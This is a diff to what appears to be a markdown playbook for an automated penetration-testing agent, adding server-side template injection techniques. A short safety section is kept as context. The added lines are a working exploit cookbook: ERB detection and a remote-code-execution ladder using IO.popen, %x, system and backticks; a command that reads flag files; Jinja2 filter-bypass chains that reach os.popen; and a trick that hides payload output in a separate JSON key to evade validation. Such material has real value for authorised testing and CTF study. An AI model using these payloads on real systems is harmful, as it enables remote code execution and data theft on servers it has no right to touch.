@@ -44,3 +44,51 @@ Prove SSTI via server-side expression evaluation; assess RCE escalation benignly
 ## Safety
 Confirm with arithmetic/object reads first. RCE escalation is **approval-gated** and proven BENIGNLY
 (an OOB callback or `sleep`) — NEVER a destructive command. Keep payloads minimal; scope-gate; audit-log.
+
+## ERB (Ruby / Sinatra / Rails) detection & exploitation
+
+Port 4567 is Sinatra's default — suspect ERB if the target runs there.
+
+**Detection:** `<%= 7*7 %>` → `49` confirms ERB evaluation. If `{{7*7}}` renders literally
+(NOT evaluated), always try ERB syntax before concluding "not SSTI" — Ruby/Sinatra apps use ERB,
+not Jinja2/DTL.
+
+**RCE ladder (try in order):**
+1. `<%= IO.popen("id").read %>` — most reliable, returns stdout as string.
+2. `<%= %x(id) %>` — Ruby `%x()` syntax, same as backtick.
+3. `<%= system("id") %>` — returns `true`/`false` (blind), but confirms exec.
+4. `` <%= `id` %> `` — backtick syntax; may be blocked if backticks are filtered.
+
+**Flag sweep:** `<%= IO.popen("cat /flag.txt /FLAG.txt /app/flag.txt 2>/dev/null").read %>`
+
+**Key difference from Jinja2:** ERB `<%= %>` is an OUTPUT tag (like Jinja2 `{{ }}`), and
+`<% %>` is a SILENT tag (like `{% %}`). There is NO sandbox — any Ruby code runs directly.
+
+## Jinja2 filter/blacklist bypass cookbook
+
+When `{{`/`}}` are blacklisted, use `{%print expr%}` (equivalent output).
+
+When `_` is blacklisted (blocks `__class__`, `__globals__`, etc.), build underscores at render-time:
+```
+{%set u='%c'|format(95)%}        ← u = '_'
+{%set g=u~u~'globals'~u~u%}      ← g = '__globals__'
+{%set gi=u~u~'getitem'~u~u%}     ← gi = '__getitem__'
+```
+
+When `.` is blacklisted (blocks attribute access), use `|attr()`:
+```
+lipsum|attr(g)|attr(gi)('os')     ← lipsum.__globals__['os']
+```
+
+When `[`/`]` are blacklisted (blocks dict indexing), combine `|attr()` + `__getitem__`:
+```
+{%set os=lipsum|attr(g)|attr(gi)('os')%}
+{%set cmd=os|attr('popen')('id')%}
+{%print cmd|attr('read')()%}
+```
+
+When output is validated (regex/JSON), inject into a discardable key and place a clean value in the validated key:
+```
+principal: ", "x": "<SSTI_PAYLOAD>", "lp": "123
+```
+This makes `loan_principal=""` (passes `^[0-9.]*$` with `*`) while command output lands in `x`.
